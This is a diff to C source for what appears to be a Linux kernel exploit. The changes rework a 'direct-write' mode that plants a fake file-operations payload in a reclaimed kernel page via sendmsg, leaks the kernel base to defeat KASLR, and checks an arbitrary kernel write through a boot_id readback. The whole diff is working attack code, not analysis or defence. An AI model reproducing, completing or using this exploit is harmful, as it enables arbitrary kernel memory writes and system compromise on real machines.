@@ -20,6 +20,10 @@ static int slide_effective_delay(void) {
   if (e && *e) { int v = atoi(e); if (v>=0 && v<=200000) return v; }
   return PSELECT_ENTER_DELAY_USEC;
 }
+static int slide_direct_mode(void) {
+  const char *dt = getenv("SLIDE_DIRECT_TARGET");
+  return dt && *dt;
+}
 atomic_int slide_attempt_no = 0;
 
 /* Sweep knobs (one build, N experiments):
@@ -243,11 +247,7 @@ void prepare_slide_pselect_fdsets(fd_set *in, fd_set *out, fd_set *ex) {
    * analogy-derived, never live-verified. */
   uint64_t k40_parent =
       fake_lock ? (uint64_t)(((uintptr_t)fake_lock + 0x200) | 1) : 1;
-  int direct_mode = 0;
-  {
-    const char *dt = getenv("SLIDE_DIRECT_TARGET");
-    direct_mode = (dt && *dt);
-  }
+  int direct_mode = slide_direct_mode();
   struct slide_waiter_word {
     int word;
     uint64_t value;
@@ -1012,6 +1012,37 @@ uint64_t slide_read_stext(void) {
   for (int i = 0; i < 8; i++) {
     leaked |= (uint64_t)raw[i] << (i * 8);
   }
+  {
+    extern uintptr_t pselect_custom_target;
+    extern uintptr_t pselect_custom_value;
+    extern int pselect_custom_shape;
+    if (slide_direct_mode() && pselect_custom_target) {
+      if ((uintptr_t)pselect_custom_target ==
+          (uintptr_t)SLIDE_RANDOM_BOOT_ID_DATA) {
+        uint64_t expected = (uint64_t)pselect_custom_value;
+        if (leaked != expected) {
+          pr_warning("slide DIRECT-WRITE NOT LANDED target=%016zx "
+                     "expected=%016llx readback=%016llx shape=%d\n",
+                     (size_t)pselect_custom_target,
+                     (unsigned long long)expected,
+                     (unsigned long long)leaked, pselect_custom_shape);
+          return 0;
+        }
+        pr_success("slide DIRECT-WRITE VERIFIED target=%016zx "
+                   "expected=%016llx readback=%016llx shape=%d\n",
+                   (size_t)pselect_custom_target,
+                   (unsigned long long)expected,
+                   (unsigned long long)leaked, pselect_custom_shape);
+        fflush(stdout); fflush(stderr);
+        fsync(STDOUT_FILENO); fsync(STDERR_FILENO);
+        return kaslr_done ? kaslr_base : (leaked ? leaked : 1);
+      }
+      pr_info("slide direct target=%016zx is not the boot_id alias; "
+              "boot_id oracle cannot verify this write\n",
+              (size_t)pselect_custom_target);
+      return kaslr_done ? kaslr_base : 0;
+    }
+  }
   if ((leaked >> 48) != 0xffff) {
     pr_warning("slide bad leaked pointer=%016llx\n",
                (unsigned long long)leaked);
@@ -1250,24 +1281,21 @@ static void slide_perf_helper_child(pid_t parent) {
 }
 
 uint64_t slide_child_leak_stext(void) {
-  /* poc direct-write mode: refresh the reclaimed page with the FOPS
-   * payload carrying SLIDE_DIRECT_TARGET/VALUE/SHAPE — the fake waiter's
-   * pi links become the write primitive (erase: *TARGET = VALUE). */
-  {
+  /* Direct-write mode is prepared in the PARENT before sendmsg().  The
+   * skb data is copied into the kernel there; rewriting skb_buf here in the
+   * child cannot change the already-reclaimed page, so only report what the
+   * parent actually armed. */
+  if (slide_direct_mode()) {
     extern uintptr_t pselect_custom_target;
     extern uintptr_t pselect_custom_value;
     extern int pselect_custom_shape;
-    const char *dt = getenv("SLIDE_DIRECT_TARGET");
-    if (dt && *dt && page_base) {
-      if (!prepare_skb_payload(page_base, PAGE_PAYLOAD_FOPS)) {
-        pr_error("slide direct payload refresh failed\n");
-      } else {
-        pr_info("slide direct payload armed target=%016zx value=%016zx shape=%d\n",
-                (size_t)pselect_custom_target, (size_t)pselect_custom_value,
-                pselect_custom_shape);
-        fflush(stdout); fflush(stderr); fsync(STDOUT_FILENO); fsync(STDERR_FILENO);
-      }
-    }
+    pr_info("slide direct payload inherited from parent page_base=%016zx "
+            "target=%016zx value=%016zx shape=%d fake_lock=%016zx "
+            "fake_w0=%016zx fake_task=%016zx\n",
+            (size_t)page_base, (size_t)pselect_custom_target,
+            (size_t)pselect_custom_value, pselect_custom_shape,
+            (size_t)fake_lock, (size_t)fake_w0, (size_t)fake_task);
+    fflush(stdout); fflush(stderr); fsync(STDOUT_FILENO); fsync(STDERR_FILENO);
   }
   {
     pid_t helper = fork();
@@ -1418,7 +1446,11 @@ int slide_leak_kernel_base(void) {
       pr_info("slide attempt %d: fork+pipe enter (out_page logged by child)\n", attempt);
       fflush(stdout); fflush(stderr); fsync(STDOUT_FILENO); fsync(STDERR_FILENO);
     }
-    page_base = prepare_good_kernel_page(PAGE_PAYLOAD_SLIDE);
+    /* Direct-write needs the custom FOPS payload in the kernel page before
+     * the child is forked; the old SLIDE payload cannot be rewritten by the
+     * child after sendmsg(). */
+    page_base = prepare_good_kernel_page(
+        slide_direct_mode() ? PAGE_PAYLOAD_FOPS : PAGE_PAYLOAD_SLIDE);
     if (!page_base || !fake_lock) {
       pr_warning("slide attempt %d skip page_base=%016zx lock=%016zx\n", attempt, (size_t)page_base, (size_t)fake_lock);
       fflush(stdout); fflush(stderr);
@@ -1459,6 +1491,12 @@ int slide_leak_kernel_base(void) {
       continue;
     }
 
+    if (slide_direct_mode()) {
+      pr_success("slide-direct-write-ok pid=%d marker=%016llx attempt=%d\n",
+                 getpid(), (unsigned long long)stext, attempt);
+      fflush(stdout); fflush(stderr); fsync(STDOUT_FILENO); fsync(STDERR_FILENO);
+      return 1;
+    }
     kaslr_base = stext;
     kaslr_slide = kaslr_base - KIMAGE_TEXT_BASE;
     kaslr_done = 1;
